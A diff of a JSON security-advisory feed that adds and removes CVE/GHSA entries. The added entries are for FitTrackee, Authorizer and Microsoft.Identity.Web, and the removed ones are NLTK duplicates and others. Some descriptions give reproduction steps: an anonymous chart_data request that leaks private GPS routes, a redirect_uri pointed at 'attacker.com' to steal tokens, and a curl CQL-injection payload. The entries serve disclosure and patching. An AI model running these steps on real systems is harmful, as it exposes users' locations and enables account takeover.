+        }
+      ],
+      "kev": false,
+      "epss": 0.0042
     },
     {
       "id": "CVE-2026-104861",
@@ -31743,6 +32581,44 @@
       ],
       "kev": false,
       "epss": 0.0038
+    },
+    {
+      "id": "CVE-2026-77479",
+      "ghsaId": "GHSA-ccv3-xq4j-5gw7",
+      "cve": "CVE-2026-77479",
+      "cwe": "CWE-863",
+      "sev": "high",
+      "summary": "FitTrackee: Map/route privacy bypass: precise GPS coordinates of a private route exposed via the chart_data API",
+      "description": "### Summary\nFitTrackee lets a workout owner set independent visibility for the route map (`map_visibility`) and the performance charts (`analysis_visibility`), and is explicitly designed to allow the map to be stricter than the analysis (e.g. \"share my charts publicly, but keep my route private\" — the standard way to hide a home address). The `chart_data` API returns the full latitude/longitude of every GPS track point but authorizes the request against `analysis_visibility` only. Anyone who can see the analysis — including unauthenticated users when analysis is public — can therefore download the complete, precise GPS route of a workout whose map the owner set to private. The map-privacy control is fully bypassed. The sibling route-geometry endpoint (`geojson`) is correctly gated on `map_visibility`, confirming coordinate data is intended to require map visibility.\n\n### Details\n`get_workout_data()` in `fittrackee/workouts/workouts.py` (~line 1503) selects the visibility gate by data type: `chart_data` is checked against `calculated_analysis_visibility`, while `geojson` is checked against `calculated_map_visibility`. However, the chart payload built by `get_chart_data_from_segment_points()` in `fittrackee/workouts/utils/geometry.py` (~line 83) always emits `latitude` and `longitude` for every point, with no map-visibility check.\n\nThe visibility model (`fittrackee/workouts/models.py`) derives `calculated_map_visibility` from `map_visibility` bounded by `analysis_visibility`, so the map can legitimately be stricter than the analysis. For `workout=public, analysis=public, map=private`, the computed values are `analysis=public` / `map=private` — so `chart_data` (gated on analysis) is served to everyone while `geojson` (gated on map) is correctly withheld.\n\nAffected endpoints (both flow through `get_workout_data`):\n- `GET /api/workouts/<workout_short_id>/chart_data`\n- `GET /api/workouts/<workout_short_id>/chart_data/segment/<segment_id>`\n\n### PoC\n1. Run FitTrackee 1.3.2 (Docker Compose shipped with the project).\n2. As the victim, upload a workout containing a GPS track (any `.gpx` with `<trkpt lat=… lon=…>`), note its short id.\n3. Set visibility to `workout=public, analysis=public, map=private` (UI or `PATCH /api/workouts/<SHORT_ID>`). The victim now believes their route/location is private.\n4. As an anonymous attacker (no `Authorization` header), confirm the map is hidden: `GET /api/workouts/<SHORT_ID>/geojson` returns `404`.\n5. Exploit: `GET /api/workouts/<SH",
+      "publishedAt": "2026-12-09T19:25:49Z",
+      "updatedAt": "2026-12-09T19:25:53Z",
+      "url": "https://github.com/advisories/GHSA-ccv3-xq4j-5gw7",
+      "references": [
+        "https://github.com/SamR1/FitTrackee/security/advisories/GHSA-ccv3-xq4j-5gw7",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-77479",
+        "https://github.com/SamR1/FitTrackee/commit/969849895f7139839e6c27025e217583dbd4e57e",
+        "https://codeberg.org/FitTrackee/FitTrackee/pulls/1196",
+        "https://github.com/SamR1/FitTrackee/releases/tag/v1.3.3",
+        "https://github.com/advisories/GHSA-ccv3-xq4j-5gw7"
+      ],
+      "patchUrls": [
+        "https://github.com/SamR1/FitTrackee/commit/969849895f7139839e6c27025e217583dbd4e57e"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "fittrackee",
+          "lt": "1.3.3",
+          "id": "CVE-2026-77479",
+          "ghsaId": "GHSA-ccv3-xq4j-5gw7",
+          "cve": "CVE-2026-77479",
+          "cwe": "CWE-863",
+          "sev": "high",
+          "note": "FitTrackee: Map/route privacy bypass: precise GPS coordinates of a private route exposed via the chart_data API"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0037
     },
     {
       "id": "CVE-2026-30867",
@@ -43689,6 +44565,82 @@
       "epss": 0.0007
     },
     {
+      "id": "CVE-2026-146404",
+      "ghsaId": "GHSA-x3f4-v83f-7wp2",
+      "cve": "CVE-2026-146404",
+      "cwe": "CWE-601",
+      "sev": "high",
+      "summary": "Authorizer: Password reset token theft and full auth token redirect via unvalidated redirect_uri",
+      "description": "Hi,\n\nI found that 6 endpoints in Authorizer accept a user-controlled `redirect_uri` and append sensitive tokens to it without validating the URL against `AllowedOrigins`. The OAuth `/app` handler validates redirect_uri at `http_handlers/app.go:46`, but the GraphQL mutations and verify_email handler skip validation entirely. An attacker can steal password reset tokens, magic link tokens, and full auth sessions (access_token + id_token + refresh_token) by pointing redirect_uri to their server. Verified against HEAD (commit 73679fa).\n\n## Affected Endpoints\n\n1. **ForgotPassword** (`internal/graphql/forgot_password.go:76-77`) - password reset tokens\n2. **MagicLinkLogin** (`internal/graphql/magic_link_login.go:150-151`) - magic link auth tokens\n3. **Signup** (`internal/graphql/signup.go:211-212`) - email verification tokens\n4. **InviteMembers** (`internal/graphql/invite_members.go:90-91`) - invitation tokens\n5. **OAuthLoginHandler** (`internal/http_handlers/oauth_login.go:18-20`) - OAuth redirect stored in state\n6. **VerifyEmailHandler** (`internal/http_handlers/verify_email.go:27,178`) - full auth tokens (access + id + refresh)\n\n## Root Cause\n\nBecause these 6 endpoints completely lack the `validators.IsValidOrigin()` check, this vulnerability bypasses secure configurations. Even if a production administrator strictly configures `AllowedOrigins` to `[\"https://my-secure-app.com\"]`, an attacker can still steal tokens by passing `https://attacker.com` to these specific GraphQL mutations. The validation only exists in the `/app` OAuth handler, not in any of the GraphQL mutations.\n\nIn `forgot_password.go:76-77`, the user-supplied `redirect_uri` is accepted without validation:\n\n    if strings.TrimSpace(refs.StringValue(params.RedirectURI)) != \"\" {\n        redirectURI = refs.StringValue(params.RedirectURI)\n    }\n\nThe reset token is appended to this URL at `internal/utils/common.go:77`:\n\n    func GetForgotPasswordURL(token, redirectURI string) string {\n        verificationURL := redirectURI + \"?token=\" + token\n        return verificationURL\n    }\n\nCompare with the OAuth flow at `internal/http_handlers/app.go:46` which validates correctly:\n\n    if !validators.IsValidOrigin(redirectURI, h.Config.AllowedOrigins) {\n        c.JSON(400, gin.H{\"error\": \"invalid redirect url\"})\n        return\n    }\n\nThis validation is missing from all 6 endpoints listed above.\n\n## Most Severe Path: Full Token Theft via verify_email\n\nAfter a user clicks the verification link, `verify_email.go:17",
+      "publishedAt": "2026-04-06T17:59:27Z",
+      "updatedAt": "2026-12-09T18:27:45Z",
+      "url": "https://github.com/advisories/GHSA-x3f4-v83f-7wp2",
+      "references": [
+        "https://github.com/authorizerdev/authorizer/security/advisories/GHSA-x3f4-v83f-7wp2",
+        "https://github.com/authorizerdev/authorizer/pull/502",
+        "https://github.com/authorizerdev/authorizer/commit/6d9bef1aaba3f867f8c769b93eb7fc80e4e7b0a2",
+        "https://github.com/authorizerdev/authorizer/releases/tag/2.0.1",
+        "https://github.com/advisories/GHSA-x3f4-v83f-7wp2"
+      ],
+      "patchUrls": [
+        "https://github.com/authorizerdev/authorizer/pull/502",
+        "https://github.com/authorizerdev/authorizer/commit/6d9bef1aaba3f867f8c769b93eb7fc80e4e7b0a2"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/authorizerdev/authorizer",
+          "lt": "0.0.0-20260329085140-6d9bef1aaba3",
+          "id": "CVE-2026-146404",
+          "ghsaId": "GHSA-x3f4-v83f-7wp2",
+          "cve": "CVE-2026-146404",
+          "cwe": "CWE-601",
+          "sev": "high",
+          "note": "Authorizer: Password reset token theft and full auth token redirect via unvalidated redirect_uri"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-145480",
+      "ghsaId": "GHSA-jfwg-rxf3-p7r9",
+      "cve": "CVE-2026-145480",
+      "cwe": "CWE-209",
+      "sev": "high",
+      "summary": "Authorizer: CQL/N1QL Injection in Cassandra and Couchbase Backends via fmt.Sprintf String Interpolation",
+      "description": "## Vulnerability Details\n\n**CWE:** CWE-943 - Improper Neutralization of Special Elements in Data Query Logic\n\nAll 66+ CQL queries in `internal/storage/db/cassandradb/` use `fmt.Sprintf` to interpolate user-controlled values directly into CQL query strings without parameterization.\n\nUnauthenticated endpoints (`signup`, `login`, `forgot_password`, `magic_link_login`) pass user input directly into CQL query strings.\n\n**Note:** This advisory covers the Cassandra CQL injection only. The Couchbase N1QL injection is tracked in a separate advisory per CVE rule 4.2.11.\n\n## Affected Code Pattern\n\n```go\n// Before (VULNERABLE) - e.g. cassandradb/user.go\nquery := fmt.Sprintf(\"SELECT ... FROM %s WHERE email = '%s'\", table, email)\nerr := p.db.Query(query).Scan(...)\n```\n\n## Steps to Reproduce\n\n1. Deploy Authorizer <= 2.0.0 with Cassandra backend\n2. Send a signup request with a CQL injection payload in the email field:\n\n```bash\ncurl -X POST http://localhost:8080/graphql \\\n  -H 'Content-Type: application/json' \\\n  -d '{\"query\":\"mutation { signup(params: { email: \\\"test'\\\" }) { message } }\"}'\n```\n\n3. The single quote breaks out of the CQL string literal, causing a CQL parse error that leaks internal schema information\n4. Crafted payloads can manipulate query logic to bypass authentication or extract data\n\n## Affected Files (10 Cassandra files)\n\n| Package | File | Queries Fixed |\n|---------|------|--------------|\n| cassandradb | user.go | 7 |\n| cassandradb | otp.go | 4 |\n| cassandradb | session_token.go | 19 |\n| cassandradb | verification_requests.go | 4 |\n| cassandradb | authenticator.go | 3 |\n| cassandradb | email_template.go | 5 |\n| cassandradb | webhook.go | 5 |\n| cassandradb | webhook_log.go | 2 |\n| cassandradb | session.go | 1 |\n| cassandradb | env.go | 2 |\n\n## Impact\n\nAn unauthenticated attacker can inject arbitrary CQL operators through the email, phone, or token parameters on public-facing endpoints (signup, login, forgot_password, magic_link_login). This enables authentication bypass and data exfiltration from the Cassandra keyspace.\n\n## Proposed Fix\n\nUse parameterized queries:\n\n```go\n// After (FIXED)\nquery := fmt.Sprintf(\"SELECT ... FROM %s WHERE email = ?\", table)\nerr := p.db.Query(query, email).Scan(...)\n```\n\nFixed in https://github.com/authorizerdev/authorizer/pull/500 (merged 2026-03-27).",
+      "publishedAt": "2026-04-06T17:56:31Z",
+      "updatedAt": "2026-12-09T18:27:04Z",
+      "url": "https://github.com/advisories/GHSA-jfwg-rxf3-p7r9",
+      "references": [
+        "https://github.com/authorizerdev/authorizer/security/advisories/GHSA-jfwg-rxf3-p7r9",
+        "https://github.com/authorizerdev/authorizer/pull/500",
+        "https://github.com/authorizerdev/authorizer/commit/73679faa53cd215c7524d651046e402c43809786",
+        "https://github.com/authorizerdev/authorizer/releases/tag/2.0.1",
+        "https://github.com/advisories/GHSA-jfwg-rxf3-p7r9"
+      ],
+      "patchUrls": [
+        "https://github.com/authorizerdev/authorizer/pull/500",
+        "https://github.com/authorizerdev/authorizer/commit/73679faa53cd215c7524d651046e402c43809786"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/authorizerdev/authorizer",
+          "lt": "0.0.0-20260327055742-73679faa53cd",
+          "id": "CVE-2026-145480",
+          "ghsaId": "GHSA-jfwg-rxf3-p7r9",
+          "cve": "CVE-2026-145480",
+          "cwe": "CWE-209",
+          "sev": "high",
+          "note": "Authorizer: CQL/N1QL Injection in Cassandra and Couchbase Backends via fmt.Sprintf String Interpolation"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
       "id": "GHSA-vwcw-r26r-22cc",
       "ghsaId": "GHSA-vwcw-r26r-22cc",
       "cve": null,
@@ -49825,6 +50777,92 @@
       "epss": 0.002
     },
     {
+      "id": "GHSA-xm6v-frgw-qpq9",
+      "ghsaId": "GHSA-xm6v-frgw-qpq9",
+      "cve": null,
+      "cwe": "CWE-302",
+      "sev": "medium",
+      "summary": "Duplicate Advisory: Microsoft.Identity.Web mishandles identity context handling for web applications",
+      "description": "### Duplicate Advisory\nThis advisory has been withdrawn because it is a duplicate of GHSA-699m-v2jh-245p. This link is maintained to preserve external references.\n\n### Original Description\nAuthentication bypass by assumed-immutable data in Microsoft Identity Web allows an authorized attacker to elevate privileges over a network.",
+      "publishedAt": "2026-10-16T18:34:57Z",
+      "updatedAt": "2026-12-09T19:11:01Z",
+      "url": "https://github.com/advisories/GHSA-xm6v-frgw-qpq9",
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-80092",
+        "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-80092",
+        "https://github.com/advisories/GHSA-xm6v-frgw-qpq9"
+      ],
+      "patchUrls": [],
+      "packages": [
+        {
+          "ecosystem": "nuget",
+          "name": "Microsoft.Identity.Web",
+          "lt": "3.16.0",
+          "id": "GHSA-xm6v-frgw-qpq9",
+          "ghsaId": "GHSA-xm6v-frgw-qpq9",
+          "cwe": "CWE-302",
+          "sev": "medium",
+          "note": "Duplicate Advisory: Microsoft.Identity.Web mishandles identity context handling for web applications"
+        },
+        {
+          "ecosystem": "nuget",
+          "name": "Microsoft.Identity.Web",
+          "ge": "4.0.0",
+          "le": "4.15.0",
+          "id": "GHSA-xm6v-frgw-qpq9",
+          "ghsaId": "GHSA-xm6v-frgw-qpq9",
+          "cwe": "CWE-302",
+          "sev": "medium",
+          "note": "Duplicate Advisory: Microsoft.Identity.Web mishandles identity context handling for web applications"
+        },
+        {
+          "ecosystem": "nuget",
+          "name": "Microsoft.Identity.Web.OWIN",
+          "lt": "3.16.0",
+          "id": "GHSA-xm6v-frgw-qpq9",
+          "ghsaId": "GHSA-xm6v-frgw-qpq9",
+          "cwe": "CWE-302",
+          "sev": "medium",
+          "note": "Duplicate Advisory: Microsoft.Identity.Web mishandles identity context handling for web applications"
+        },
+        {
+          "ecosystem": "nuget",
+          "name": "Microsoft.Identity.Web.OWIN",
+          "ge": "4.0.0",
+          "le": "4.15.0",
+          "id": "GHSA-xm6v-frgw-qpq9",
+          "ghsaId": "GHSA-xm6v-frgw-qpq9",
+          "cwe": "CWE-302",
+          "sev": "medium",
+          "note": "Duplicate Advisory: Microsoft.Identity.Web mishandles identity context handling for web applications"
+        },
+        {
+          "ecosystem": "nuget",
+          "name": "Microsoft.Identity.Web.OWIN",
+          "ge": "4.16.0",
+          "lt": "4.16.1",
+          "id": "GHSA-xm6v-frgw-qpq9",
+          "ghsaId": "GHSA-xm6v-frgw-qpq9",
+          "cwe": "CWE-302",
+          "sev": "medium",
+          "note": "Duplicate Advisory: Microsoft.Identity.Web mishandles identity context handling for web applications"
+        },
+        {
+          "ecosystem": "nuget",
+          "name": "Microsoft.Identity.Web",
+          "ge": "4.16.0",
+          "lt": "4.16.1",
+          "id": "GHSA-xm6v-frgw-qpq9",
+          "ghsaId": "GHSA-xm6v-frgw-qpq9",
+          "cwe": "CWE-302",
+          "sev": "medium",
+          "note": "Duplicate Advisory: Microsoft.Identity.Web mishandles identity context handling for web applications"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
       "id": "GHSA-q9f6-q6m5-f5h2",
       "ghsaId": "GHSA-q9f6-q6m5-f5h2",
       "cve": null,
@@ -50213,615 +51251,6 @@
           "cwe": "CWE-129",
           "sev": "high",
           "note": "blakesmith/ar: Denial of service through negative archive-member size"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-x8xr-mj9x-6h7w",
-      "ghsaId": "GHSA-x8xr-mj9x-6h7w",
-      "cve": null,
-      "cwe": "CWE-115",
-      "sev": "medium",
-      "summary": "Duplicate Advisory: image EXIF Rotation & PNG tRNS Transparency Not Normalized, Causing Mismatch Between Model Input and Expectations",
-      "description": "## Duplicate Advisory\n\nThis advisory has been withdrawn because it is a duplicate of GHSA-8jr5-v98p-w75m. This link is maintained to preserve external references.\n\n## Original Description\nA flaw was found in vLLM, an open-source library for large language model inference. This vulnerability arises from improper handling of image metadata, specifically EXIF orientation and PNG transparency (tRNS) data, during image processing. When images are converted to RGB, transparency information may be implicitly discarded or remapped, leading to unexpected rendering of transparent pixels and distortion of input content. This can result in the model misinterpreting image content, potentially affecting the integrity of processed data.",
-      "publishedAt": "2026-06-17T18:35:47Z",
-      "updatedAt": "2026-11-25T15:32:18Z",
-      "url": "https://github.com/advisories/GHSA-x8xr-mj9x-6h7w",
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-12491",
-        "https://access.redhat.com/security/cve/CVE-2026-12491",
-        "https://bugzilla.redhat.com/show_bug.cgi?id=2489786",
-        "https://access.redhat.com/errata/RHSA-2026:103315",
-        "https://access.redhat.com/errata/RHSA-2026:103421",
-        "https://access.redhat.com/errata/RHSA-2026:103423",
-        "https://github.com/advisories/GHSA-x8xr-mj9x-6h7w"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "vllm",
-          "ge": "0.11.0",
-          "le": "0.23.0",
-          "id": "GHSA-x8xr-mj9x-6h7w",
-          "ghsaId": "GHSA-x8xr-mj9x-6h7w",
-          "cwe": "CWE-115",
-          "sev": "medium",
-          "note": "Duplicate Advisory: image EXIF Rotation & PNG tRNS Transparency Not Normalized, Causing Mismatch Between Model Input and Expectations"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-jjpq-qx77-qjwj",
-      "ghsaId": "GHSA-jjpq-qx77-qjwj",
-      "cve": null,
-      "cwe": "CWE-78",
-      "sev": "critical",
-      "summary": "Duplicate Advisory: AVideo API vulnerable to OS command injection through an unescaped FFmpeg process keyword",
-      "description": "### Duplicate Advisory\nThis advisory has been withdrawn because it is a duplicate of GHSA-j44m-77cc-p3cc. This link is maintained to preserve external references.\n\n### Original Description\nAVideo through 29.0 contains an OS command injection vulnerability in plugin/API/standAlone/functions.php where the listFFmpegProcesses() function interpolates unsanitized keyword parameters inside single quotes without escaping. Attackers who can craft a valid encrypted codeToExec payload can break out of the single-quoted grep context and execute arbitrary OS commands as the web-server user.",
-      "publishedAt": "2026-07-16T15:33:10Z",
-      "updatedAt": "2026-11-24T20:54:02Z",
-      "url": "https://github.com/advisories/GHSA-jjpq-qx77-qjwj",
-      "references": [
-        "https://github.com/WWBN/AVideo/security/advisories/GHSA-j44m-77cc-p3cc",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-63304",
-        "https://www.vulncheck.com/advisories/avideo-through-os-command-injection-via-listffmpegprocesses",
-        "https://github.com/advisories/GHSA-jjpq-qx77-qjwj"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "composer",
-          "name": "wwbn/avideo",
-          "lt": "29.1.0",
-          "id": "GHSA-jjpq-qx77-qjwj",
-          "ghsaId": "GHSA-jjpq-qx77-qjwj",
-          "cwe": "CWE-78",
-          "sev": "critical",
-          "note": "Duplicate Advisory: AVideo API vulnerable to OS command injection through an unescaped FFmpeg process keyword"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "CVE-2026-93753",
-      "ghsaId": "GHSA-gcqx-w48m-w2h4",
-      "cve": "CVE-2026-93753",
-      "cwe": "CWE-1321",
-      "sev": "low",
-      "summary": "Withdrawn Advisory: deepmerge mergeObject() allows prototype poisoning of returned objects",
-      "description": "## Withdrawn Advisory\n\nThis advisory has been withdrawn because it does not describe a security vulnerability. This link is maintained to preserve external references.\n\n## Original Description\ndeepmerge through 4.3.1 contains a prototype poisoning vulnerability in the mergeObject() function that fails to properly validate keys being written to target objects. Attackers can supply malicious source objects in merge operations to inject attacker-controlled properties into the returned object's prototype, causing applications to inherit unintended values when accessing properties without own-property checks.",
-      "publishedAt": "2026-09-18T18:31:44Z",
-      "updatedAt": "2026-11-16T18:55:42Z",
-      "url": "https://github.com/advisories/GHSA-gcqx-w48m-w2h4",
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-93753",
-        "https://github.com/TehShrike/deepmerge/issues/273",
-        "https://github.com/TehShrike/deepmerge/blob/5b87756a5671635679001cbac72aa42f23472c81/index.js#L39-L60",
-        "https://www.vulncheck.com/advisories/deepmerge-through-4.3.1-prototype-poisoning-via-mergeobject",
-        "https://github.com/advisories/GHSA-gcqx-w48m-w2h4"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "deepmerge",
-          "ge": "4.2.0",
-          "le": "4.3.1",
-          "id": "CVE-2026-93753",
-          "ghsaId": "GHSA-gcqx-w48m-w2h4",
-          "cve": "CVE-2026-93753",
-          "cwe": "CWE-1321",
-          "sev": "low",
-          "note": "Withdrawn Advisory: deepmerge mergeObject() allows prototype poisoning of returned objects"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-6665-2vj3-h76r",
-      "ghsaId": "GHSA-6665-2vj3-h76r",
-      "cve": null,
-      "cwe": "CWE-400",
-      "sev": "high",
-      "summary": "Duplicate Advisory: Quadratic-time CPU denial of service in Tree.chomsky_normal_form right-factor binarization via list.pop(0)",
-      "description": "## Duplicate Advisory\n\nThis advisory has been withdrawn because it is a duplicate of GHSA-r53h-rw34-8h97. This link is maintained to preserve external references.\n\n## Original Description\nNLTK before 3.10.4 contains a denial of service vulnerability in Tree.chomsky_normal_form that allows remote attackers to exhaust CPU through quadratic-time right-factor binarization using list.pop(0). Attackers can supply a wide flat treebank tree parsed by Tree.fromstring to force tens of seconds of single-threaded CPU consumption, blocking the processing thread.",
-      "publishedAt": "2026-11-13T12:31:16Z",
-      "updatedAt": "2026-11-14T00:06:58Z",
-      "url": "https://github.com/advisories/GHSA-6665-2vj3-h76r",
-      "references": [
-        "https://github.com/nltk/nltk/security/advisories/GHSA-r53h-rw34-8h97",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-126298",
-        "https://www.vulncheck.com/advisories/nltk-before-3.10.4-quadratic-cpu-denial-of-service-via-tree-chomsky-normal-form",
-        "https://github.com/advisories/GHSA-6665-2vj3-h76r"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "nltk",
-          "lt": "3.10.4",
-          "id": "GHSA-6665-2vj3-h76r",
-          "ghsaId": "GHSA-6665-2vj3-h76r",
-          "cwe": "CWE-400",
-          "sev": "high",
-          "note": "Duplicate Advisory: Quadratic-time CPU denial of service in Tree.chomsky_normal_form right-factor binarization via list.pop(0)"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-qvhx-rvgc-jhwf",
-      "ghsaId": "GHSA-qvhx-rvgc-jhwf",
-      "cve": null,
-      "cwe": "CWE-400",
-      "sev": "high",
-      "summary": "Duplicate Advisory: Quadratic-time CPU denial of service in ConllCorpusReader SRL instance builder via nested span rescan",
-      "description": "## Duplicate Advisory\n\nThis advisory has been withdrawn because it is a duplicate of GHSA-v8f3-6phw-6mh9. This link is maintained to preserve external references.\n\n## Original Description\nNLTK before 3.10.4 contains a quadratic-time denial of service vulnerability in ConllCorpusReader._get_srl_instances that allows remote attackers to exhaust CPU through nested span rescans. Attackers can supply a crafted CoNLL SRL corpus with many predicates and span columns, placing the head span last, to pin a core for minutes.",
-      "publishedAt": "2026-11-13T12:31:16Z",
-      "updatedAt": "2026-11-14T00:04:16Z",
-      "url": "https://github.com/advisories/GHSA-qvhx-rvgc-jhwf",
-      "references": [
-        "https://github.com/nltk/nltk/security/advisories/GHSA-v8f3-6phw-6mh9",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-126297",
-        "https://www.vulncheck.com/advisories/nltk-before-3.10.4-cpu-denial-of-service-via-conllcorpusreader-srl-instances",
-        "https://github.com/advisories/GHSA-qvhx-rvgc-jhwf"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "nltk",
-          "lt": "3.10.4",
-          "id": "GHSA-qvhx-rvgc-jhwf",
-          "ghsaId": "GHSA-qvhx-rvgc-jhwf",
-          "cwe": "CWE-400",
-          "sev": "high",
-          "note": "Duplicate Advisory: Quadratic-time CPU denial of service in ConllCorpusReader SRL instance builder via nested span rescan"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-f7j6-hf97-9v99",
-      "ghsaId": "GHSA-f7j6-hf97-9v99",
-      "cve": null,
-      "cwe": "CWE-22",
-      "sev": "high",
-      "summary": "Duplicate Advisory: BllipParser passes caller-supplied model paths to the bllipparser C extension with no pathsec check, enabling arbitrary read",
-      "description": "## Duplicate Advisory\n\nThis advisory has been withdrawn because it is a duplicate of GHSA-fg9w-wfp5-j933. This link is maintained to preserve external references.\n\n## Original Description\n\nNLTK from 3.10.0 before 3.10.4 contains an arbitrary file read vulnerability in BllipParser that allows attackers to open files outside NLTK data roots by supplying unvalidated model paths. Attackers controlling parser_model, reranker_features, reranker_weights, or from_unified_model_dir() input can make the bllipparser C extension read sensitive files or block on FIFOs and devices.",
-      "publishedAt": "2026-11-13T12:31:16Z",
-      "updatedAt": "2026-11-13T23:20:11Z",
-      "url": "https://github.com/advisories/GHSA-f7j6-hf97-9v99",
-      "references": [
-        "https://github.com/nltk/nltk/security/advisories/GHSA-fg9w-wfp5-j933",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-126295",
-        "https://www.vulncheck.com/advisories/nltk-3.10.0-before-3.10.4-arbitrary-file-read-via-bllipparser-model-paths",
-        "https://github.com/advisories/GHSA-f7j6-hf97-9v99"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "nltk",
-          "lt": "3.10.4",
-          "id": "GHSA-f7j6-hf97-9v99",
-          "ghsaId": "GHSA-f7j6-hf97-9v99",
-          "cwe": "CWE-22",
-          "sev": "high",
-          "note": "Duplicate Advisory: BllipParser passes caller-supplied model paths to the bllipparser C extension with no pathsec check, enabling arbitrary read"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-jh6r-h4rx-2j3w",
-      "ghsaId": "GHSA-jh6r-h4rx-2j3w",
-      "cve": null,
-      "cwe": "CWE-400",
-      "sev": "high",
-      "summary": "Duplicate Advisory: Quadratic-time CPU denial of service in NLTK CCG lexicon parser (fromstring) on wide bracket bodies and operator chains",
-      "description": "## Duplicate Advisory\n\nThis advisory has been withdrawn because it is a duplicate of GHSA-89p3-fcch-88ph. This link is maintained to preserve external references.\n\n## Original Description\nNLTK before 3.10.4 contains a denial of service vulnerability in the CCG lexicon parser fromstring that allows remote attackers to exhaust CPU by supplying wide inputs. Attackers can submit lexicon text with long flat bracket bodies or operator chains, triggering quadratic string re-slicing in matchBrackets and augParseCategory that blocks worker threads.",
-      "publishedAt": "2026-11-13T12:31:16Z",
-      "updatedAt": "2026-11-13T23:04:16Z",
-      "url": "https://github.com/advisories/GHSA-jh6r-h4rx-2j3w",
-      "references": [
-        "https://github.com/nltk/nltk/security/advisories/GHSA-89p3-fcch-88ph",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-126299",
-        "https://www.vulncheck.com/advisories/nltk-before-3.10.4-quadratic-time-denial-of-service-via-ccg-lexicon-fromstring",
-        "https://github.com/advisories/GHSA-jh6r-h4rx-2j3w"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "nltk",
-          "lt": "3.10.4",
-          "id": "GHSA-jh6r-h4rx-2j3w",
-          "ghsaId": "GHSA-jh6r-h4rx-2j3w",
-          "cwe": "CWE-400",
-          "sev": "high",
-          "note": "Duplicate Advisory: Quadratic-time CPU denial of service in NLTK CCG lexicon parser (fromstring) on wide bracket bodies and operator chains"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-g5wx-957h-f4wj",
-      "ghsaId": "GHSA-g5wx-957h-f4wj",
-      "cve": null,
-      "cwe": "CWE-73",
-      "sev": "medium",
-      "summary": "Duplicate Advisory: Path Traversal in save_maxent_params / load_maxent_params Allow Arbitrary File READ/WRITE",
-      "description": "## Duplicate Advisory\n\nThis advisory has been withdrawn because it is a duplicate of GHSA-59f9-gqg8-mqpj. This link is maintained to preserve external references.\n\n## Original Description\n\nNLTK before 3.10.4 contains a path traversal vulnerability in save_maxent_params() and load_maxent_params() that bypasses the pathsec filesystem restriction mechanism. Attackers who control the tab_dir argument can read or overwrite model parameter files outside permitted data roots, because the functions call Python's built-in open() directly.",
-      "publishedAt": "2026-11-13T12:31:16Z",
-      "updatedAt": "2026-11-13T21:42:31Z",
-      "url": "https://github.com/advisories/GHSA-g5wx-957h-f4wj",
-      "references": [
-        "https://github.com/nltk/nltk/security/advisories/GHSA-59f9-gqg8-mqpj",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-126296",
-        "https://www.vulncheck.com/advisories/nltk-before-3.10.4-path-traversal-via-save-maxent-params-and-load-maxent-params",
-        "https://github.com/advisories/GHSA-g5wx-957h-f4wj"
-      ],
-      "patchUrls": [],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "nltk",
-          "lt": "3.10.4",
-          "id": "GHSA-g5wx-957h-f4wj",
-          "ghsaId": "GHSA-g5wx-957h-f4wj",
-          "cwe": "CWE-73",
-          "sev": "medium",
-          "note": "Duplicate Advisory: Path Traversal in save_maxent_params / load_maxent_params Allow Arbitrary File READ/WRITE"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-rg32-vgf9-927c",
-      "ghsaId": "GHSA-rg32-vgf9-927c",
-      "cve": null,
-      "cwe": "CWE-407",
-      "sev": "medium",
-      "summary": "Duplicate Advisory: Quadratic CPU exhaustion in TreebankWordTokenizer.span_tokenize via list.pop(0) in quote-restore loop",
-      "description": "## Duplicate Advisory\n\nThis advisory has been withdrawn because it is a duplicate of GHSA-ffr9-mgrr-wcvr. This link is maintained to preserve external references.\n\n## Original Description\nNLTK from 3.2.5 before 3.10.4 contains an algorithmic complexity vulnerability in TreebankWordTokenizer.span_tokenize that allows remote attackers to cause quadratic CPU consumption through repeated list.pop(0) calls. Attackers can submit long runs of double-quote characters to services span-tokenizing untrusted text, exhausting a CPU core and degrading availability.",
